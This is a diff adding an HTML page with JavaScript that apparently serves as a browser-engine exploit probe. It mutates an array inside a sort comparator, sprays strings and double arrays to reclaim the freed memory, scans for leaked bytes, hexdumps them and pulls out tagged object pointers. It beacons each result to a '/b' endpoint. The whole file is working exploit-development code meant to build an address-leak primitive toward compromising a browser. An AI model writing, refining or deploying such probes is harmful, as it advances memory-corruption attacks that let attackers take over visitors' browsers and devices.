@@ -1,0 +1,94 @@
+<!doctype html>
+<html><head><meta charset="utf-8"><title>sort reclamation addrof probe v3</title>
+<style>body{background:#fff;color:#000;font-family:monospace;font-size:14px;padding:8px;} pre{white-space:pre-wrap;}</style>
+</head><body><pre id="out">loading...</pre>
+<script>
+var out = document.getElementById('out');
+function beacon(s) { try { (new Image()).src = "/b?e=" + encodeURIComponent(s) + "&t=" + (new Date().getTime()); } catch (e) {} }
+function log(s) { out.innerHTML += s + "\n"; beacon(s); }
+function yieldThen(fn) { setTimeout(fn, 120); }
+function hx2(n) { var s = n.toString(16); return s.length < 2 ? "0" + s : s; }
+var PI = Math.PI;
+function mk64() { var a = []; for (var j = 0; j < 64; j++) a[j] = PI; return a; }
+
+var tmpBig = [];
+for (var bb = 0; bb < 1300; bb++) tmpBig[bb] = "A";
+var BIG = tmpBig.join("");
+
+var lengths = [];
+for (var L = 712; L <= 808; L += 4) lengths.push(L);
+var idx = 0;
+
+function tryLength(L) {
+    try {
+        var marker = { tag: 0x41424344 };
+        var arr = [];
+        for (var i = 0; i < 64; i++) arr[i] = marker;
+        var strings = new Array(80);
+        var safety = new Array(100);
+        for (var z0 = 0; z0 < 80; z0++) strings[z0] = "";
+        for (var z1 = 0; z1 < 100; z1++) safety[z1] = null;
+        var nc = 0;
+        arr.sort(function (a, b) {
+            nc++;
+            if (nc === 1) {
+                arr[512] = 2000000;
+                for (var s = 0; s < 80; s++) strings[s] = BIG.substring(0, L);
+                for (var t = 0; t < 100; t++) safety[t] = mk64();
+            }
+            return 0;
+        });
+
+        var found = -1, pos = -1, nonstr = -1;
+        var cs = [0, 4, 8, 12, 16, 20, 24, 28, 32, 36, 40, 44, 48, 52, 56, 60, 64, 72, 80, 96, 112, 128];
+        for (var k = 0; k < strings.length && found < 0; k++) {
+            var str = strings[k];
+            if (typeof str !== "string") { nonstr = k; break; }
+            for (var q = 0; q < cs.length; q++) {
+                if (str.charCodeAt(cs[q]) !== 65) { found = k; pos = cs[q]; break; }
+            }
+        }
+        if (nonstr >= 0) {
+            log("NONSTRING_AT L=" + L + " k=" + nonstr + " type=" + typeof strings[nonstr]);
+            return false;
+        }
+        if (found >= 0) {
+            log("HIT L=" + L + " string#" + found + " firstpos=" + pos);
+            var hexdump = "";
+            var startp = pos - 8; if (startp < 0) startp = 0;
+            for (var j = startp; j < startp + 56 && j < L; j++) hexdump += hx2(strings[found].charCodeAt(j)) + " ";
+            log("HEX " + hexdump);
+            for (var j2 = startp; j2 + 8 <= startp + 56 && j2 + 8 <= L; j2++) {
+                var c4 = strings[found].charCodeAt(j2 + 4);
+                var c5 = strings[found].charCodeAt(j2 + 5);
+                var c6 = strings[found].charCodeAt(j2 + 6);
+                var c7 = strings[found].charCodeAt(j2 + 7);
+                if (c4 === 254 && c5 === 255 && c6 === 255 && c7 === 255) {
+                    var b0 = strings[found].charCodeAt(j2);
+                    var b1 = strings[found].charCodeAt(j2 + 1);
+                    var b2 = strings[found].charCodeAt(j2 + 2);
+                    var b3 = strings[found].charCodeAt(j2 + 3);
+                    var ptr = (b0 | (b1 << 8) | (b2 << 16) | (b3 << 24)) >>> 0;
+                    log("TAG_FOUND at char " + j2 + " ptr=0x" + ptr.toString(16));
+                }
+            }
+            return true;
+        }
+    } catch (e) {
+        log("EXC L=" + L + " " + e);
+    }
+    return false;
+}
+
+log("ADDROF_PROBE_LOADED_V3");
+function step() {
+    if (idx >= lengths.length) { log("ADDROF_PROBE_DONE none"); return; }
+    var L = lengths[idx++];
+    if (idx === 1 || idx % 5 === 0) log("trying L=" + L);
+    var hit = tryLength(L);
+    if (hit) { log("ADDROF_PROBE_DONE hit L=" + L); return; }
+    yieldThen(step);
+}
+yieldThen(step);
+</script>
+</body></html>
